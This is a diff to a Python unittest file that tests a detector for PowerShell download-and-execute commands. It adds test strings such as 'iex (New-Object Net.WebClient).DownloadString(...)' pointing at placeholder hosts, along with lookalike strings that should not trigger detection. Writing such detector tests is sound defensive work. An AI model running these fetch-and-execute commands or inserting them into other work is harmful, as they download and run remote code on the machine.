@@ -48,6 +48,10 @@ class DetectorTests(unittest.TestCase):
             "Invoke-WebRequest $u\n  | iex": [2],
             "$wc.DownloadString($u) | iex": [1],
             "iex ((New-Object Net.WebClient).DownloadString($u))": [1],
+            # An unwrapped download member call is an expression argument (#128 review).
+            "iex (New-Object Net.WebClient).DownloadString('https://example.invalid/a.ps1')": [1],
+            "Invoke-Expression (New-Object System.Net.WebClient).DownloadString('https://x')": [1],
+            "iex $w.DownloadString($u)": [1],
             "iex $(iwr $u -UseBasicParsing)": [1],
             'iex "$(irm $u)"': [1],
             'Write-Host "$(irm $u | iex)"': [1],
@@ -66,6 +70,12 @@ class DetectorTests(unittest.TestCase):
             "irm $u && iex $x": [],
             # Lookalikes: no fetch, no executor, a string, or a gated command word.
             "iex { irm $u }": [],
+            "iex irm $u": [],
+            "iex $w.DownloadString": [],
+            "iex (New-Object Net.WebClient).DownloadFile($u, $p)": [],
+            "Write-Host (New-Object Net.WebClient).DownloadString($u)": [],
+            # Not assessed (documented): an evaluator inside a ForEach-Object block fed by the pipeline.
+            "irm $u | % { iex $_ }": [],
             "Get-Command iex, irm": [],
             "$x.irm | iex": [],
             "Write-Output 'irm' | Out-Null": [],
